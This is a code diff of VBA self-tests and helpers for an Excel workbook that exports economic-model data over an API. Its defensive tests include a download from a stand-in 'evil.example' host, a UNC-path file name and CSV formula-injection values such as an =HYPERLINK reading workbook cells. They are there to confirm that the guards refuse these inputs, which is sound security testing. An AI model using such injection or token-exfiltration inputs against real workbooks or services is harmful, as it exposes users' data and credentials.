+        cell.NumberFormat = "@"      ' text format first, or Excel creates the formula again
         cell.Value = imported
         LogLine "Kept as text rather than as a formula: " & SHEET_DATA & "!" & _
                       cell.Address(False, False) & " = " & Left$(imported, 200)
     Next cell
 End Sub
 
-' Public so the Clear data sheet button goes through the same code an import does -
-' see ClearData.
+' Empties a sheet, including any query tables and tables left on it.
 Public Sub ClearSheet(ByVal ws As Worksheet)
-    ' Query tables and list objects both hold connections from previous runs.
     Do While ws.QueryTables.Count > 0
         ws.QueryTables(1).Delete
     Loop
@@ -1240,8 +1062,11 @@ Public Sub ClearSheet(ByVal ws As Worksheet)
 End Sub
 
 '=============================================================================
-' modUi.bas
+' modUi
 '=============================================================================
+
+
+'--- Buttons ------------------------------------------------------------------
 
 Public Sub RunExport()
     Dim ok As Boolean
@@ -1284,10 +1109,7 @@ Private Sub Finish(ByVal ok As Boolean, ByVal message As String)
     MsgBox message, IIf(ok, vbInformation, vbExclamation), "GMWO export"
 End Sub
 
-' The error number and description are passed in rather than read from Err here.
-' VBA clears Err on Exit Sub and on any On Error statement, so a helper that reaches
-' for Err itself works only as long as nothing between the failure and this call
-' happens to touch it - a dependency no reader should have to verify.
+' Takes the error details as arguments because the calls below can reset Err.
 Private Sub ReportUnexpected(ByVal errNumber As Long, ByVal errDescription As String)
     ClearStatus
     LogLine "UNEXPECTED ERROR " & errNumber & ": " & errDescription
@@ -1300,10 +1122,7 @@ Private Sub ReportUnexpected(ByVal errNumber As Long, ByVal errDescription As St
            vbCritical, "GMWO export"
 End Sub
 
-' The failure branch matters more than the success one. This is the control the whole
-' "clear it before you send the file on" instruction rests on, so it has to be able to
-' say it did not work - silently doing nothing while showing the reassuring message
-' would send a client off to share a workbook with a live token in it.
+' Users rely on this before sharing the file, so it must say when the token is still there.
 Public Sub ClearToken()
     If Not SetCfgValue("cfg_AccessToken", vbNullString) Then
         LogLine "Access token NOT cleared - the cfg_AccessToken cell could not be written"
@@ -1321,9 +1140,6 @@ Public Sub ClearToken()
            vbInformation, "GMWO export"
 End Sub
 
-' Clears the sheet the same way an import does, by calling the same code. Doing it
-' by hand here once meant this button left list objects behind that a real import
-' would have removed.
 Public Sub ClearData()
     ClearSheet ThisWorkbook.Worksheets(SHEET_DATA)
 
@@ -1351,12 +1167,8 @@ Public Sub ClearStatus()
     Application.StatusBar = False
 End Sub
 
-' Writes the outcome to the Last run cell. Never raises: the Config sheet ships
-' protected (the API base URL cell is locked), and if a client tightens that
-' protection further, or protects the sheet again by hand with formatting
-' disallowed, then colouring this cell fails. That must not turn a completed export
-' into "something went wrong" - RunExport's error handler would catch it after the
-' work was already finished. The Log sheet has the same message either way.
+' Writes the outcome to the Last run cell. Errors are ignored, because sheet protection
+' can block this and that should not make a finished export look like a failure.
 Public Sub SetResult(ByVal text As String, ByVal ok As Boolean)
     Dim cell As Range
 
@@ -1369,14 +1181,8 @@ Public Sub SetResult(ByVal text As String, ByVal ok As Boolean)
     On Error GoTo 0
 End Sub
 
-' Appends a timestamped line to the Log sheet. Never raises: logging must not be the
-' thing that breaks an export.
-'
-' The two suppressions are scoped to the statements that can actually fail - a missing
-' or renamed Log sheet, and writes to a sheet a client has protected. Everything
-' between them is arithmetic over a worksheet already known to exist, so it is left
-' uncovered deliberately: a fault there is a bug in this procedure and should surface
-' as one rather than disappear.
+' Appends a timestamped line to the Log sheet. A missing or protected Log sheet is
+' ignored, so that logging cannot stop an export.
 Public Sub LogLine(ByVal text As String)
     Dim ws As Worksheet
     Dim nextRow As Long
@@ -1391,13 +1197,17 @@ Public Sub LogLine(ByVal text As String)
 
     On Error Resume Next
     ws.Cells(nextRow, 1).Value = Format$(Now, "yyyy-mm-dd hh:nn:ss")
-    ws.Cells(nextRow, 2).Value = Left$(text, 32000)
+    ' The apostrophe makes Excel store text, so a line starting with "=" is not a formula.
+    ws.Cells(nextRow, 2).Value = "'" & Left$(text, 32000)
     On Error GoTo 0
 End Sub
 
 '=============================================================================
-' modSelfTest.bas
+' modSelfTest
 '=============================================================================
+
+
+'--- Interactive entry points -------------------------------------------------
 
 Public Sub SelfTest_BuildBody()
     Dim body As String
@@ -1407,9 +1217,6 @@ Public Sub SelfTest_BuildBody()
 
     body = BuildRequestBody(seriesCount, usedSeriesTable)
 
-    ' The two blocks on the Selection sheet are alternatives, and a client who has
-    ' filled in both gets no hint of that from the count alone. Saying which one the
-    ' number came from is the whole reason this button is worth pressing twice.
     If usedSeriesTable Then
         source = "They come from the exact combinations table on the right of the " & _
                  SHEET_SELECTION & " sheet. The three lists on the left are not being used."
@@ -1468,9 +1275,7 @@ Failed:
     SelfTest_RunAllQuiet = "Self-test raised error " & Err.Number & ": " & Err.Description
 End Function
 
-' The check list, in one place. The button and the build gate must run the same
-' checks: listed twice, a check added for one would silently not be run by the other,
-' and verify-workbook.ps1 would stop covering it without anything failing.
+' The checks run by the "Check this workbook" button.
 Private Sub RunAllChecks(ByRef failures As Collection)
     CheckJsonHandling failures
     CheckRequestBody failures
@@ -1480,10 +1285,11 @@ Private Sub RunAllChecks(ByRef failures As Collection)
     CheckLocationList failures
     CheckConfigLock failures
     CheckCfgWrite failures
+    CheckLogText failures
 End Sub
 
-' Automation-only: pushes a csv through the real import path and inspects what
-' landed on the Data sheet. Returns "" when every check passed.
+' Imports a sample csv with known contents and checks the Data sheet. Not run by a
+' button, because it replaces the user's data. Returns "" when every check passed.
 Public Function SelfTest_ImportCsvQuiet(ByVal filePath As String) As String
     Dim failures As Collection
     Dim ws As Worksheet
@@ -1506,18 +1312,13 @@ Public Function SelfTest_ImportCsvQuiet(ByVal filePath As String) As String
     Check failures, "trailing column not shifted by embedded commas", _
           CStr(ws.Range("E2").Value), "D7BT@UK"
 
-    ' The locale check: without TextFileDecimalSeparator this reads as 1084667
-    ' on a machine whose regional settings use a comma for decimals.
     CheckTrue failures, "108.4667 parsed as a decimal, not 1084667", _
           IsNumeric(ws.Range("C2").Value) And _
           Abs(CDbl(ws.Range("C2").Value) - 108.4667) < 0.00001
 
     Check failures, "no live query left behind", CStr(ws.QueryTables.Count), "0"
 
-    ' Row 4 of the test csv carries fields that Excel's text import turns into live
-    ' formulas: "=1+1", an =HYPERLINK(..) that reads another cell of this workbook,
-    ' and a leading-plus field. NeutraliseFormulas has to have turned all
-    ' three back into text. The single most important check here is the last one.
+    ' Row 4 of the sample csv contains fields that Excel would import as formulas.
     CheckTrue failures, "an injected formula is not left as a formula", _
           Not ws.Range("B4").HasFormula
     Check failures, "an injected formula is kept as its own text", _
@@ -1526,24 +1327,16 @@ Public Function SelfTest_ImportCsvQuiet(ByVal filePath As String) As String
           Not ws.Range("D4").HasFormula
     CheckTrue failures, "the HYPERLINK text is still readable in the cell", _
           InStr(1, CStr(ws.Range("D4").Value), "HYPERLINK", vbTextCompare) > 0
-    ' Excel resolves a leading "+" to "=" as it imports, so what is kept is the
-    ' formula it made rather than the "+1+2" in the file. Either way it is inert.
     CheckTrue failures, "a leading-plus field is not left as a formula", _
           Not ws.Range("E4").HasFormula
-    ' The other half of the same guarantee, and the one that would break real
-    ' exports if NeutraliseFormulas ever grew ambitious: a leading "-" makes a
-    ' formula only when what follows is not a number, so the negative values that
-    ' fill a difference or percentage-change series are numbers and must stay
-    ' numbers, untouched and still numeric.
+    ' Negative numbers also start with a symbol, but must stay numeric.
     CheckTrue failures, "a negative value is left alone, as a number", _
           IsNumeric(ws.Range("C4").Value) And _
           Abs(CDbl(ws.Range("C4").Value) - (-1.5)) < 0.00001
 
     Check failures, "no formulas anywhere on the sheet", CStr(FormulaCount(ws)), "0"
 
-    ' How row 1 is presented, both ways round. The second import is the same file
-    ' down the same path with only the flag changed, which is what a Classic_h
-    ' export does - and it has to leave the first row looking like the data it is.
+    ' Import the same file with and without a header row.
     CheckTrue failures, "row 1 is bold when the format has a header row", _
           CBool(ws.Range("A1").Font.Bold)
 
@@ -1558,15 +1351,10 @@ Failed:
     SelfTest_ImportCsvQuiet = "Csv import raised error " & Err.Number & ": " & Err.Description
 End Function
 
-' Automation-only: the tblSeries path, which nothing else here reaches. That table
-' ships empty, so BuildSeriesSelection always takes the cross product and
-' FromSeriesTable and RowValue are never called by the other
-' checks. Returns "" when every check passed.
+' Checks exporting from tblSeries. Returns "" when every check passed.
 '
-' It is not on the "Check this workbook" button, and must not be put there: it writes
-' to tblSeries, and a diagnostic has no business editing a client's own selections.
-' It declines to run rather than touch a table that already has rows, and puts back
-' what it wrote even when a check raises.
+' Not run by a button, because it writes to tblSeries, which may hold the user's own
+' selections. It stops if the table already has rows.
 Public Function SelfTest_SeriesTableQuiet() As String
     Dim failures As Collection
     Dim lo As ListObject
@@ -1599,22 +1387,17 @@ Public Function SelfTest_SeriesTableQuiet() As String
         Exit Function
     End If
 
-    ' Both halves of "which block was used" are checked here rather than in
-    ' RunAllChecks, because this is the only entry point that knows the state of
-    ' tblSeries: the guard above has just established that it is empty, and the rows
-    ' below are written by this check itself. On the button, where a client may
-    ' legitimately have filled that table in, neither half could be asserted.
     seriesSelection = BuildSeriesSelection(seriesCount, usedSeriesTable)
     CheckTrue failures, "an empty tblSeries leaves the three lists in charge", Not usedSeriesTable
 
     fallbackTransformation = DefaultTransformation()
     rowsBefore = lo.ListRows.Count
 
-    ' Row 1 leaves Transformation and ValueType blank, so RowValue has to fall back.
+    ' Row 1 leaves Transformation and ValueType blank, to test the defaults.
     lo.DataBodyRange.Cells(1, 1).Value = "GDP"
     lo.DataBodyRange.Cells(1, 2).Value = "UK"
 
-    ' Row 2 carries its own Transformation - the other half of RowValue.
+    ' Row 2 has its own Transformation.
     lo.ListRows.Add
     lo.DataBodyRange.Cells(2, 1).Value = "CPI"
     lo.DataBodyRange.Cells(2, 2).Value = "GERMANY"
@@ -1653,9 +1436,7 @@ Failed:
     SelfTest_SeriesTableQuiet = "Series table check raised error " & errNumber & ": " & errDescription
 End Function
 
-' Puts tblSeries back as it was found - rows this check added are deleted and the
-' cells it wrote are cleared. Only ever called after CountA found the table empty, so
-' clearing the body cannot discard anything a client typed.
+' Removes the added rows and clears the table. Only call this if tblSeries started empty.
 Private Sub RestoreSeriesTable(ByVal lo As ListObject, ByVal rowsBefore As Long)
     Do While lo.ListRows.Count > rowsBefore
         lo.ListRows(lo.ListRows.Count).Delete
@@ -1664,8 +1445,8 @@ Private Sub RestoreSeriesTable(ByVal lo As ListObject, ByVal rowsBefore As Long)
     If Not lo.DataBodyRange Is Nothing Then lo.DataBodyRange.ClearContents
 End Sub
 
-' Automation-only: the whole export flow with no dialogs, for a scripted live
-' test. Returns the outcome message prefixed OK or FAILED.
+' Runs a real export without showing any messages. Needs an access token and a network
+' connection. Returns the outcome, starting with OK or FAILED.
 Public Function LiveTest_RunExportQuiet() As String
     Dim message As String
     Dim ok As Boolean
@@ -1681,13 +1462,8 @@ End Function
 
 '--- The checks ---------------------------------------------------------------
 
-' The download guard in  That request carries the access token and its url
-' comes from the API's response rather than the Config sheet, so the host is
-' checked before the token is attached. These pin the comparison, including the two
-' tricks a prefix test would wave through.
-'
-' Safe to run offline: a refused download returns its message before touching the
-' network or the disk.
+' Checks that downloads, which carry the access token, are refused unless they come from
+' the base url's host over https. Refused downloads never touch the network.
 Private Sub CheckDownloadGuard(ByRef failures As Collection)
     Dim expected As String
     Dim probeFile As String
@@ -1706,14 +1482,12 @@ Private Sub CheckDownloadGuard(ByRef failures As Collection)
     CheckTrue failures, "plain http does not match https", _
           UrlOrigin("http://model.oxfordeconomics.com/api") <> expected
 
-    ' The positive case matters as much as the refusals: this is the actual
-    ' DownloadUrl recorded from the live API in CheckJsonHandling above, and the
-    ' guard has to let it through or exports stop working.
+    ' An example of a genuine download address, which must be allowed.
     Check failures, "the genuine artifact url is allowed through", _
           UrlOrigin("https://model.oxfordeconomics.com/api/v1/operations/23614/artifact/411cece1-104f-415e-aac9-1f7d740dac26"), _
           expected
 
-    ' Through the real entry point, not just the helper.
+    ' The same checks through HttpDownloadToFile itself.
     probeFile = ThisWorkbook.Path & "\gmwo-download-guard-check.tmp"
 
     message = HttpDownloadToFile("https://evil.example/artifact/1", probeFile)
@@ -1724,14 +1498,7 @@ Private Sub CheckDownloadGuard(ByRef failures As Collection)
     CheckTrue failures, "download from a credentials-in-url host is refused", Len(message) > 0
     CheckTrue failures, "that refusal writes no file either", Len(Dir$(probeFile)) = 0
 
-    ' The scheme, which the comparison above cannot police on its own: it measures the
-    ' artifact url against cfg_BaseUrl, so if the base were http an http artifact url
-    ' would match it exactly and the guard would pass while the token went out in
-    ' clear text. IsHttpsUrl tests against a constant instead.
-    '
-    ' These pin the predicate. The backstop that uses it in OpenRequest cannot
-    ' be checked offline - it builds a live WinHttpRequest - so it is covered by
-    ' inspection and by the two callers tested here and in ValidateConfig, not by this.
+    ' https is checked separately, because an http download would match an http base url.
     CheckTrue failures, "the base url this workbook ships with is https", _
           IsHttpsUrl(CfgBaseUrl())
     CheckTrue failures, "plain http is not accepted as https", _
@@ -1742,11 +1509,12 @@ Private Sub CheckDownloadGuard(ByRef failures As Collection)
           Not IsHttpsUrl("not a url at all")
     CheckTrue failures, "a scheme that merely begins with https is not accepted", _
           Not IsHttpsUrl("httpsx://model.oxfordeconomics.com")
+
+    ' Creates a request without sending it.
+    CheckTrue failures, "requests carrying the token do not follow redirects", _
+          Not CBool(OpenRequest("GET", "https://model.oxfordeconomics.com/api", 120000).Option(6))
 End Sub
 
-' SafeFileName. The artifact filename arrives in the API's response and
-' is the only thing between that response and a file written to the client's disk,
-' so what it refuses matters as much as what it tidies up.
 Private Sub CheckFileName(ByRef failures As Collection)
     Check failures, "an ordinary artifact name is left alone", _
           SafeFileName("series-2020-2023_Oct23_1 25yr.csv"), _
@@ -1759,8 +1527,7 @@ Private Sub CheckFileName(ByRef failures As Collection)
     Check failures, "a UNC path cannot be smuggled in", _
           SafeFileName("\\server\share\evil.csv"), "__server_share_evil.csv"
 
-    ' The extension is forced, so a response cannot have this workbook write a file
-    ' Windows would treat as anything other than a csv.
+    ' Files are always saved as .csv.
     Check failures, "another spreadsheet extension is not trusted", _
           SafeFileName("quarterly.xlsx"), "quarterly.xlsx.csv"
     Check failures, "an executable extension is not trusted", _
@@ -1773,10 +1540,6 @@ Private Sub CheckFileName(ByRef failures As Collection)
           SafeFileName(""), "gmwo-export.csv"
 End Sub
 
-' FormatHasHeaderRow, which is what decides whether modImport bolds and
-' freezes the first row of the Data sheet. Classic_h is the only format whose first
-' line is a series rather than column headings, so it is the only one that answers
-' False - and the only one where bolding row 1 would be labelling data as a heading.
 Private Sub CheckHeaderRowFormats(ByRef failures As Collection)
     CheckTrue failures, "Classic_h has no header row", _
           Not FormatHasHeaderRow("Classic_h")
@@ -1787,25 +1550,12 @@ Private Sub CheckHeaderRowFormats(ByRef failures As Collection)
     CheckTrue failures, "Default has a header row", _
           FormatHasHeaderRow("Default")
 
-    ' A client can type into the Output format box, and the API may add formats this
-    ' workbook has never heard of. Either way the first row stays bold, which is the
-    ' milder of the two ways to be wrong.
     CheckTrue failures, "an unrecognised format is assumed to have one", _
           FormatHasHeaderRow("SomethingTheApiAddedLater")
 End Sub
 
-' The Location dropdowns and the list behind them.
-'
-' Those codes are the Global Economic Model's own sector list, read out of the model
-' repo when the workbook was built and written down the right of the Start here
-' sheet; loc_Codes names that column so data validation on the Selection sheet can
-' reach it, which it cannot do with a plain cross-sheet reference.
-'
-' Both Location columns refuse anything not in the list, so this is checked from the
-' other direction to everything else here: if the list or the rule has gone, a client
-' is not merely unprotected, they may be unable to enter a location at all. Pasting
-' still bypasses Excel validation entirely - nothing in a workbook can prevent that -
-' which is the more reason to know the rule itself is still in place.
+' Checks the Location dropdowns and the list of codes behind them (loc_Codes, on the
+' Start here sheet). Without that list, users may be unable to enter any location.
 Private Sub CheckLocationList(ByRef failures As Collection)
     Dim codes As Range
     Dim locations As ListObject
@@ -1817,8 +1567,7 @@ Private Sub CheckLocationList(ByRef failures As Collection)
         Exit Sub
     End If
 
-    ' The model has upwards of a hundred sectors. An exact count would fail every time
-    ' the model gains one, so this only catches a list that arrived empty or truncated.
+    ' Not an exact count, because the model's list of locations can grow.
     CheckTrue failures, "the location code list is populated", Application.CountA(codes) > 50
 
     Set locations = FindTable("tblLocations")
@@ -1838,22 +1587,15 @@ Private Sub CheckLocationList(ByRef failures As Collection)
     End If
 End Sub
 
-' What a cell's list validation reads from, or "" when it has no validation at all.
-' Validation.Formula1 raises rather than returning empty on a cell with none, and an
-' unvalidated cell is exactly what this is looking for.
+' The source of a cell's dropdown list, or "" when it has none.
 Private Function ValidationSource(ByVal cell As Range) As String
     On Error Resume Next
     ValidationSource = cell.Validation.Formula1
     On Error GoTo 0
 End Function
 
-' The API base URL cell. Its value decides where the access token is sent, so it
-' ships locked behind sheet protection - see the note in build-workbook.ps1. These
-' checks fail if the file has been altered since it was built, which is the point.
-'
-' If a client has been asked to change the base URL and has unprotected the sheet
-' to do it, expect these to fail: that is the check working, not the file being
-' broken.
+' Checks that the API base URL cell is locked, because it decides where the access token
+' is sent. This fails if someone has unprotected the Config sheet, even on purpose.
 Private Sub CheckConfigLock(ByRef failures As Collection)
     Dim ws As Worksheet
     Dim baseUrl As Range
@@ -1868,8 +1610,7 @@ Private Sub CheckConfigLock(ByRef failures As Collection)
     End If
     CheckTrue failures, "the API base URL cell is locked", CBool(baseUrl.Locked)
 
-    ' The cells a client types into, and the two the code itself writes to. A lock
-    ' on any of these would break the workbook rather than protect it.
+    ' These must stay unlocked: the user or the code writes to them.
     CheckTrue failures, "the access token cell is still editable", _
           Not CBool(NamedRange("cfg_AccessToken").Locked)
     CheckTrue failures, "the forecast path cell is still editable", _
@@ -1880,14 +1621,8 @@ Private Sub CheckConfigLock(ByRef failures As Collection)
           Not CBool(NamedRange("cfg_Status").Locked)
 End Sub
 
-' SetCfgValue reports whether the write actually landed, and ClearToken is built on
-' that answer: the button a client presses before sharing the file has to be able to
-' say it did not work. Silently doing nothing while showing the reassuring message is
-' how a live access token leaves the building.
-'
-' cfg_Status is the subject rather than cfg_AccessToken - a check must never write to
-' the token cell - and it is put back either way. Check and CheckTrue never raise, so
-' the restore at the end is reached even when an assertion fails.
+' Checks that SetCfgValue reports whether a write worked, which ClearToken relies on.
+' Uses cfg_Status, because a check must never overwrite the user's token.
 Private Sub CheckCfgWrite(ByRef failures As Collection)
     Dim before As String
 
@@ -1914,11 +1649,26 @@ Private Sub CheckCfgWrite(ByRef failures As Collection)
     SetCfgValue "cfg_Status", before
 End Sub
 
+' Checks that log lines starting with "=" are stored as text, not read as formulas.
+Private Sub CheckLogText(ByRef failures As Collection)
+    Dim ws As Worksheet
+
+    Set ws = ThisWorkbook.Worksheets(SHEET_LOG)
+
+    LogLine "=== self-test heading ==="
+    Check failures, "a log heading beginning with = is kept", _
+          CStr(ws.Cells(ws.Rows.Count, 1).End(xlUp).Offset(0, 1).Value), "=== self-test heading ==="
+
+    LogLine "=1+1"
+    Check failures, "a formula-shaped log line is kept as text", _
+          CStr(ws.Cells(ws.Rows.Count, 1).End(xlUp).Offset(0, 1).Value), "=1+1"
+End Sub
+
 Private Sub CheckJsonHandling(ByRef failures As Collection)
     Dim postResponse As String
     Dim awaitResponse As String
 
-    ' Both payloads are copied from the cell outputs in export/export.ipynb.
+    ' Example responses taken from export/export.ipynb.
     postResponse = "{""Artifacts"": [], ""Resources"": [], ""Id"": ""23614""," & _
         " ""CreatedAt"": ""2023-10-16T10:30:14.22+00:00"", ""StartedAt"": null," & _
         " ""CompletedAt"": null, ""Status"": ""Queued"", ""Duration"": null," & _
@@ -1952,13 +1702,11 @@ Private Sub CheckJsonHandling(ByRef failures As Collection)
     Check failures, "a longer key is not matched by a shorter one", _
           JsonScalar("{""ForecastId"": ""nope"", ""Id"": ""yes""}", "Id"), "yes"
 
-    ' Pins the known limitation rather than pretending it is not there: JsonScalar
-    ' is flat, so on an await response "Id" finds Artifacts[0].Id, not the
-    ' operation id. modExport therefore only ever reads Id from the POST reply.
+    ' JsonScalar ignores nesting, so in an /await response "Id" is the artifact's id.
+    ' modExport only reads the operation id from the POST response.
     Check failures, "await ""Id"" is the artifact id, by design", _
           JsonScalar(awaitResponse, "Id"), "411cece1-104f-415e-aac9-1f7d740dac26"
 
-    ' Escaping, both directions.
     Check failures, "unescapes quotes and backslashes", _
           JsonScalar("{""X"":""a\""b\\c""}", "X"), "a""b\c"
     Check failures, "escapes quotes and backslashes", _
@@ -1970,13 +1718,11 @@ Private Sub CheckJsonHandling(ByRef failures As Collection)
           "/oxford-economics/releases/Global Economic Model/Jul26_2 25yr"
 End Sub
 
-' Exercises modConfig + modExport against the workbook's own sheets.
+' Checks the request built from the workbook's current settings and selections.
 Private Sub CheckRequestBody(ByRef failures As Collection)
     Dim body As String
     Dim seriesCount As Long
-    ' Read but not asserted on: this runs on the button, where tblSeries may well have
-    ' rows a client put there. SelfTest_SeriesTableQuiet pins both of its values.
-    Dim usedSeriesTable As Boolean
+    Dim usedSeriesTable As Boolean       ' checked in SelfTest_SeriesTableQuiet instead
     Dim indicators As Collection
     Dim locations As Collection
     Dim transformations As Collection
@@ -1992,8 +1738,7 @@ Private Sub CheckRequestBody(ByRef failures As Collection)
     Check failures, "series count is indicators x locations x transformations", _
           CStr(seriesCount), CStr(indicators.Count * locations.Count * transformations.Count)
 
-    ' Several transformations in one request: each must reach the body, and the
-    ' same indicator+location must appear once per transformation.
+    ' Each indicator and location pair must appear once per transformation.
     For t = 1 To transformations.Count
         CheckContains failures, "transformation " & transformations(t) & " is in the request", _
               body, """Transformation"":""" & transformations(t) & """"
@@ -2013,8 +1758,7 @@ Private Sub CheckRequestBody(ByRef failures As Collection)
           """,""To"":""" & CfgValue("cfg_To") & """}"
     CheckContains failures, "series selection is an array", body, """SeriesSelection"":["
 
-    ' Only that it is present and non-empty: the value carries a timestamp, so
-    ' there is nothing stable to compare it against.
+    ' The name contains a timestamp, so only check that it is there.
     CheckContains failures, "operation name is sent", body, """OperationName"":"""
 
     If indicators.Count > 0 And locations.Count > 0 And transformations.Count > 0 Then
@@ -2024,7 +1768,7 @@ Private Sub CheckRequestBody(ByRef failures As Collection)
               """,""Transformation"":""" & transformations(1) & """}"
     End If
 
-    ' Optional properties are omitted at their defaults, as the notebook describes.
+    ' Optional settings are left out when they match the API's defaults.
     If StrComp(CfgValue("cfg_Format"), "Default", vbTextCompare) = 0 Then
         CheckMissing failures, "Format omitted when Default", body, """Format"""
     End If
@@ -2038,7 +1782,7 @@ Private Sub CheckRequestBody(ByRef failures As Collection)
     Check failures, "body is a single JSON object", _
           Left$(body, 1) & Right$(body, 1), "{}"
 
-    ' Touches modHttp so a compile error in it cannot hide behind never being called.
+    ' Checks that the wait between retries runs without an error.
     SleepResponsive 0
 End Sub
 
@@ -2080,8 +1824,7 @@ Private Sub CheckMissing(ByRef failures As Collection, ByVal description As Stri
     End If
 End Sub
 
-' Formulas left on a sheet. SpecialCells raises rather than returning an empty
-' range when there are none, so the answer to "none at all" arrives as an error.
+' Number of formulas on a sheet. SpecialCells raises an error when there are none.
 Private Function FormulaCount(ByVal ws As Worksheet) As Long
     Dim found As Range
 
@@ -2108,8 +1851,7 @@ Private Sub Fail(ByRef failures As Collection, ByVal text As String)
     LogLine "  FAIL  " & text
 End Sub
 
-' What the two Quiet entry points return: "" when nothing failed, otherwise one
-' failure per line, which is what build-workbook.ps1 and verify-workbook.ps1 print.
+' One failure per line, or "" when nothing failed.
 Private Function FailureLines(ByVal failures As Collection) As String
     Dim i As Long
 
